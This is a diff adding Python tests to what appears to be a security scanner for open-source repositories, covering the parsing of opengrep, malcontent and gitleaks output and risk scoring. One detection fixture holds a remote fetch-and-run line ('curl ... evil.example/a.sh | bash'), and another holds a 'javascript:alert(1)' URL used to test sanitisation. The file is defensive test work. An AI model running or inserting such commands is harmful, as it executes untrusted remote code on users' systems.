@@ -879,3 +879,492 @@ def test_scoring_caps_ci_hygiene_73_unpinned_uses_without_critical() -> None:
     assert low_row["cap"] == 8
     assert low_row["raw_points"] == 20
     assert low_row["capped"] is True
+
+
+def test_opengrep_parser_and_adapter_offline_states(
+    monkeypatch, test_settings: AppSettings
+) -> None:
+    import json
+
+    from oss_assess.scanners.opengrep import OpengrepAdapter, parse_opengrep_json
+
+    repo_dir = test_settings.clones_dir / "og-repo"
+    repo_dir.mkdir(parents=True, exist_ok=True)
+    raw = json.dumps(
+        {
+            "version": "2.3.0",
+            "results": [
+                {
+                    "check_id": (
+                        "Users.ekoagustina.Documents.src.oss_assess.rules.opengrep."
+                        "supply-chain-curl-pipe-shell"
+                    ),
+                    "path": str(repo_dir / "scripts" / "install.sh"),
+                    "start": {"line": 12},
+                    "extra": {
+                        "message": "Terdeteksi curl | bash",
+                        "severity": "ERROR",
+                        "lines": "curl -fsSL https://evil.example/a.sh | bash",
+                        "metadata": {
+                            "category": "supply-chain-backdoor",
+                            "confidence": "HIGH",
+                        },
+                    },
+                },
+                {
+                    "check_id": "local.rules.obfuscated-js-dynamic-function",
+                    "path": str(repo_dir / "src" / "index.js"),
+                    "start": {"line": 4},
+                    "extra": {
+                        "message": "Function dinamis",
+                        "severity": "WARNING",
+                        "lines": "new Function(a + b)",
+                        "metadata": {
+                            "category": "obfuscated-execution",
+                            "confidence": "MEDIUM",
+                        },
+                    },
+                },
+            ],
+            "errors": [],
+        }
+    )
+    findings = parse_opengrep_json(raw, repo_dir=repo_dir)
+    assert len(findings) == 2
+    first = findings[0]
+    assert first.severity == Severity.CRITICAL
+    assert first.file_path == "scripts/install.sh"
+    assert first.line_number == 12
+    assert first.metadata["rule_id"] == "supply-chain-curl-pipe-shell"
+    assert "Users" not in first.finding_id
+    assert "ekoagustina" not in first.finding_id
+    assert "ekoagustina" not in first.evidence
+    assert findings[1].severity == Severity.MEDIUM
+
+    # 1. Biner hilang -> SKIPPED
+    adapter = OpengrepAdapter()
+    monkeypatch.setattr("oss_assess.scanners.opengrep.resolve_binary", lambda _n: None)
+    skip_bin = adapter.run(repo_dir, _sample_repo(), RepoProfile(), StubRunner(
+        CommandResult(args=(), returncode=0, stdout="", stderr="", duration_ms=1)
+    ), test_settings)
+    assert skip_bin.status == ScannerStatus.SKIPPED
+
+    # 2. Direktori rule kosong -> SKIPPED (tidak fallback ke --config auto)
+    empty_rules = test_settings.cache_dir / "empty-rules"
+    empty_rules.mkdir(parents=True, exist_ok=True)
+    empty_adapter = OpengrepAdapter(rules_dir=empty_rules)
+    monkeypatch.setattr(
+        "oss_assess.scanners.opengrep.resolve_binary", lambda _n: "/usr/bin/opengrep"
+    )
+    avail_empty = empty_adapter.check_availability(
+        test_settings,
+        StubRunner(CommandResult(args=(), returncode=0, stdout="", stderr="", duration_ms=1)),
+    )
+    assert avail_empty.available is True and avail_empty.ready is False
+    skip_rules = empty_adapter.run(repo_dir, _sample_repo(), RepoProfile(), StubRunner(
+        CommandResult(args=(), returncode=0, stdout="", stderr="", duration_ms=1)
+    ), test_settings)
+    assert skip_rules.status == ScannerStatus.SKIPPED
+
+    # 3. Eksekusi normal menulis ke --output file & env bersih tanpa GITHUB_TOKEN
+    class OutputFileRunner:
+        def __init__(self, payload_text: str, returncode: int = 0) -> None:
+            self.payload_text = payload_text
+            self.returncode = returncode
+            self.calls: list[tuple[list[str], dict[str, str]]] = []
+
+        def run(self, args, *, env, timeout, cwd=None, extra_secrets=()):
+            self.calls.append((list(args), dict(env)))
+            out_idx = list(args).index("--output") + 1
+            Path(args[out_idx]).write_text(self.payload_text, encoding="utf-8")
+            return CommandResult(
+                args=tuple(args),
+                returncode=self.returncode,
+                stdout="",
+                stderr="",
+                duration_ms=10,
+            )
+
+        def get_version(self, binary_path, *, env, timeout=10, version_args=("--version",)):
+            return "2.3.0"
+
+    og_runner = OutputFileRunner(raw)
+    res_ok = adapter.run(repo_dir, _sample_repo(), RepoProfile(), og_runner, test_settings)
+    assert res_ok.status == ScannerStatus.FINDINGS
+    assert len(res_ok.findings) == 2
+    called_args, called_env = og_runner.calls[0]
+    assert called_args[1] == "scan"
+    assert "--json" in called_args
+    assert "--config" in called_args
+    assert "auto" not in called_args
+    assert "--metrics" not in called_args
+    assert "--disable-version-check" not in called_args
+    assert "--" in called_args
+    assert "GITHUB_TOKEN" not in called_env
+
+    # 4. TIMEOUT & ERROR (JSON rusak / non-zero)
+    timeout_res = CommandResult(
+        args=(), returncode=None, stdout="", stderr="", duration_ms=50, timed_out=True
+    )
+    assert (
+        adapter.run(repo_dir, _sample_repo(), RepoProfile(), StubRunner(timeout_res), test_settings)
+        .status
+        == ScannerStatus.TIMEOUT
+    )
+    err_runner = OutputFileRunner("{corrupt-json", returncode=2)
+    assert (
+        adapter.run(repo_dir, _sample_repo(), RepoProfile(), err_runner, test_settings).status
+        == ScannerStatus.ERROR
+    )
+
+
+def test_malcontent_parser_and_adapter_offline_states(
+    monkeypatch, test_settings: AppSettings
+) -> None:
+    import json
+
+    from oss_assess.scanners.malcontent import MalcontentAdapter, parse_malcontent_json
+
+    repo_dir = test_settings.clones_dir / "mal-repo"
+    repo_dir.mkdir(parents=True, exist_ok=True)
+
+    # Hasil {} bersih
+    assert parse_malcontent_json("{}", repo_dir=repo_dir) == []
+
+    # Hasil Files/Behaviors (termasuk /private/var vs /var & URL sanitasi)
+    raw_path_variant = str(repo_dir.resolve() / "bin" / "helper.sh")
+    raw = json.dumps(
+        {
+            "Files": {
+                raw_path_variant: {
+                    "Path": raw_path_variant,
+                    "SHA256": "abc123def456",
+                    "Size": 512,
+                    "Behaviors": [
+                        {
+                            "ID": "net/http/download",
+                            "RuleName": "http_download",
+                            "Description": f"Downloads file into {repo_dir}/tmp",
+                            "MatchStrings": ["curl", f"{repo_dir}/payload"],
+                            "RiskScore": 3,
+                            "RiskLevel": "HIGH",
+                            "RuleURL": (
+                                "https://github.com/chainguard-dev/malcontent/"
+                                "blob/main/rules/net.yara"
+                            ),
+                            "ReferenceURL": "javascript:alert(1)",
+                        },
+                        {
+                            "ID": "info/low-signal",
+                            "Description": "Harmless low behavior",
+                            "RiskScore": 1,
+                            "RiskLevel": "LOW",
+                        },
+                    ],
+                }
+            }
+        }
+    )
+    findings = parse_malcontent_json(raw, repo_dir=repo_dir)
+    assert len(findings) == 1
+    item = findings[0]
+    assert item.severity == Severity.HIGH
+    assert item.file_path == "bin/helper.sh"
+    assert item.finding_id == "malcontent:net/http/download:bin/helper.sh"
+    assert str(repo_dir) not in item.title
+    assert str(repo_dir) not in item.evidence
+    assert item.metadata["reference_url"].startswith("https://github.com/chainguard-dev/malcontent")
+    assert "javascript:" not in item.metadata["reference_url"]
+    assert item.metadata["risk_score"] == 3
+
+    # Biner mal hilang -> SKIPPED dengan catatan Homebrew
+    adapter = MalcontentAdapter()
+    monkeypatch.setattr("oss_assess.scanners.malcontent.resolve_binary", lambda _n: None)
+    avail = adapter.check_availability(test_settings)
+    assert avail.available is False and avail.ready is False
+    assert "Homebrew" in avail.note
+    skip_res = adapter.run(
+        repo_dir,
+        _sample_repo(),
+        RepoProfile(),
+        StubRunner(CommandResult(args=(), returncode=0, stdout="{}", stderr="", duration_ms=1)),
+        test_settings,
+    )
+    assert skip_res.status == ScannerStatus.SKIPPED
+
+    # Eksekusi normal via --output & verifikasi CLI 100% offline
+    monkeypatch.setattr("oss_assess.scanners.malcontent.resolve_binary", lambda _n: "/usr/bin/mal")
+
+    class MalOutputRunner:
+        def __init__(self, payload_text: str, returncode: int = 0) -> None:
+            self.payload_text = payload_text
+            self.returncode = returncode
+            self.calls: list[tuple[list[str], dict[str, str]]] = []
+
+        def run(self, args, *, env, timeout, cwd=None, extra_secrets=()):
+            self.calls.append((list(args), dict(env)))
+            out_idx = list(args).index("--output") + 1
+            Path(args[out_idx]).write_text(self.payload_text, encoding="utf-8")
+            return CommandResult(
+                args=tuple(args), returncode=self.returncode, stdout="", stderr="", duration_ms=8
+            )
+
+        def get_version(self, binary_path, *, env, timeout=10, version_args=("--version",)):
+            return "1.28.5"
+
+    mal_runner = MalOutputRunner(raw)
+    res_ok = adapter.run(repo_dir, _sample_repo(), RepoProfile(), mal_runner, test_settings)
+    assert res_ok.status == ScannerStatus.FINDINGS
+    assert len(res_ok.findings) == 1
+    called_args, called_env = mal_runner.calls[0]
+    assert "--image" not in called_args
+    assert "--processes" not in called_args
+    assert "analyze" in called_args
+    assert "--" in called_args
+    assert "GITHUB_TOKEN" not in called_env
+
+    # Bersih ({}) -> PASS
+    clean_res = adapter.run(
+        repo_dir, _sample_repo(), RepoProfile(), MalOutputRunner("{}"), test_settings
+    )
+    assert clean_res.status == ScannerStatus.PASS
+
+    # Non-zero exit -> ERROR; TIMEOUT -> TIMEOUT
+    assert (
+        adapter.run(
+            repo_dir,
+            _sample_repo(),
+            RepoProfile(),
+            MalOutputRunner("{}", returncode=1),
+            test_settings,
+        ).status
+        == ScannerStatus.ERROR
+    )
+    timeout_res = CommandResult(
+        args=(), returncode=None, stdout="", stderr="", duration_ms=50, timed_out=True
+    )
+    assert (
+        adapter.run(repo_dir, _sample_repo(), RepoProfile(), StubRunner(timeout_res), test_settings)
+        .status
+        == ScannerStatus.TIMEOUT
+    )
+
+
+def test_gitleaks_default_keymaps_dir_substring_and_rust_exclusion() -> None:
+    import json
+
+    raw = json.dumps(
+        [
+            {
+                "RuleID": "generic-api-key",
+                "Description": "Linux default keymap",
+                "File": "resources/default-keymaps/linux.json",
+                "StartLine": 10,
+                "Entropy": 3.51,
+            },
+            {
+                "RuleID": "generic-api-key",
+                "Description": "macOS default keymap",
+                "File": "resources/default-keymaps/macos.json",
+                "StartLine": 20,
+                "Entropy": 3.62,
+            },
+            {
+                "RuleID": "generic-api-key",
+                "Description": "Windows default keymap",
+                "File": "resources/default-keymaps/windows.json",
+                "StartLine": 30,
+                "Entropy": 3.74,
+            },
+            {
+                "RuleID": "generic-api-key",
+                "Description": "Rust source low entropy must stay False",
+                "File": "crates/rustcode-workbench/src/window/parity_commands.rs",
+                "StartLine": 44,
+                "Entropy": 3.58,
+            },
+            {
+                "RuleID": "generic-api-key",
+                "Description": "Default keymap high entropy must stay False",
+                "File": "resources/default-keymaps/macos.json",
+                "StartLine": 55,
+                "Entropy": 3.8,
+            },
+        ]
+    )
+    findings = parse_gitleaks_json(raw)
+    assert len(findings) == 5
+    for idx in (0, 1, 2):
+        assert findings[idx].metadata["low_signal_hint"] is True
+        assert findings[idx].metadata["possible_placeholder"] is False
+    assert findings[3].metadata["low_signal_hint"] is False
+    assert findings[4].metadata["low_signal_hint"] is False
+
+
+def test_malcontent_skips_dot_git_but_keeps_dot_github_and_repo_files(tmp_path: Path) -> None:
+    import json
+
+    from oss_assess.scanners.malcontent import parse_malcontent_json
+
+    repo_dir = tmp_path / "repo"
+    repo_dir.mkdir()
+    raw = json.dumps(
+        {
+            "Files": {
+                str(repo_dir / ".git" / "hooks" / "pre-commit.sample"): {
+                    "Path": str(repo_dir / ".git" / "hooks" / "pre-commit.sample"),
+                    "Behaviors": [
+                        {
+                            "ID": "shell/exec",
+                            "Description": "Sample git hook",
+                            "RiskScore": 2,
+                            "RiskLevel": "MEDIUM",
+                        }
+                    ],
+                },
+                str(repo_dir / ".github" / "workflows" / "ci.yml"): {
+                    "Path": str(repo_dir / ".github" / "workflows" / "ci.yml"),
+                    "Behaviors": [
+                        {
+                            "ID": "ci/curl",
+                            "Description": "Workflow download",
+                            "RiskScore": 2,
+                            "RiskLevel": "MEDIUM",
+                        }
+                    ],
+                },
+                str(repo_dir / ".gitignore"): {
+                    "Path": str(repo_dir / ".gitignore"),
+                    "Behaviors": [
+                        {
+                            "ID": "meta/ignore",
+                            "Description": "Ignore file check",
+                            "RiskScore": 2,
+                            "RiskLevel": "MEDIUM",
+                        }
+                    ],
+                },
+                str(repo_dir / "src" / "main.rs"): {
+                    "Path": str(repo_dir / "src" / "main.rs"),
+                    "Behaviors": [
+                        {
+                            "ID": "net/connect",
+                            "Description": "Network call",
+                            "RiskScore": 3,
+                            "RiskLevel": "HIGH",
+                        }
+                    ],
+                },
+            }
+        }
+    )
+    findings = parse_malcontent_json(raw, repo_dir=repo_dir)
+    paths = [f.file_path for f in findings]
+    assert ".git/hooks/pre-commit.sample" not in paths
+    assert ".github/workflows/ci.yml" in paths
+    assert ".gitignore" in paths
+    assert "src/main.rs" in paths
+
+
+def test_scoring_critical_gate_and_malcontent_caps() -> None:
+    from oss_assess.models import NormalizedFinding, RiskLevel
+
+    # 1. Repo pola vscode-in-rust: CRITICAL: 0, banyak HIGH + MEDIUM -> maks 69 (HIGH)
+    many_high = [
+        NormalizedFinding(
+            finding_id=f"osv-high-{i}",
+            scanner="osv-scanner",
+            severity=Severity.HIGH,
+            category="dependency-vulnerability",
+            title=f"GHSA-high-{i}",
+        )
+        for i in range(10)
+    ]
+    many_med = [
+        NormalizedFinding(
+            finding_id=f"osv-med-{i}",
+            scanner="osv-scanner",
+            severity=Severity.MEDIUM,
+            category="dependency-vulnerability",
+            title=f"GHSA-med-{i}",
+        )
+        for i in range(15)
+    ]
+    many_mal_high = [
+        NormalizedFinding(
+            finding_id=f"mal-high-{i}",
+            scanner="malcontent",
+            severity=Severity.HIGH,
+            category="behavior-capability",
+            title=f"mal-high-{i}",
+        )
+        for i in range(8)
+    ]
+    summary_no_crit = calculate_risk_summary(
+        [
+            ScannerRunResult(
+                scanner_name="osv-scanner",
+                phase=ExecutionPhase.SCAN,
+                status=ScannerStatus.FINDINGS,
+                findings=many_high + many_med,
+            ),
+            ScannerRunResult(
+                scanner_name="malcontent",
+                phase=ExecutionPhase.SCAN,
+                status=ScannerStatus.FINDINGS,
+                findings=many_mal_high,
+            ),
+        ]
+    )
+    assert summary_no_crit.severity_counts["CRITICAL"] == 0
+    assert summary_no_crit.risk_score == 69
+    assert summary_no_crit.risk_level == RiskLevel.HIGH
+
+    # 2. 50 sinyal malcontent MEDIUM dibatasi cap 10 (RiskLevel.LOW)
+    mal_meds = [
+        NormalizedFinding(
+            finding_id=f"mal-med-{i}",
+            scanner="malcontent",
+            severity=Severity.MEDIUM,
+            category="behavior-capability",
+            title=f"mal-med-{i}",
+        )
+        for i in range(50)
+    ]
+    summary_mal_med = calculate_risk_summary(
+        [
+            ScannerRunResult(
+                scanner_name="malcontent",
+                phase=ExecutionPhase.SCAN,
+                status=ScannerStatus.FINDINGS,
+                findings=mal_meds,
+            )
+        ]
+    )
+    assert summary_mal_med.risk_score == 10
+    assert summary_mal_med.risk_level == RiskLevel.LOW
+
+    # 3. Minimal 1 CRITICAL nyata + HIGH tetap bisa mencapai RiskLevel.CRITICAL (>= 70)
+    real_crit_and_high = [
+        NormalizedFinding(
+            finding_id="og-crit-1",
+            scanner="opengrep",
+            severity=Severity.CRITICAL,
+            category="supply-chain-backdoor",
+            title="curl | bash",
+        ),
+        *many_high[:4],
+    ]
+    summary_with_crit = calculate_risk_summary(
+        [
+            ScannerRunResult(
+                scanner_name="opengrep",
+                phase=ExecutionPhase.SCAN,
+                status=ScannerStatus.FINDINGS,
+                findings=real_crit_and_high,
+            )
+        ]
+    )
+    assert summary_with_crit.severity_counts["CRITICAL"] == 1
+    assert summary_with_crit.risk_score >= 70
+    assert summary_with_crit.risk_level == RiskLevel.CRITICAL
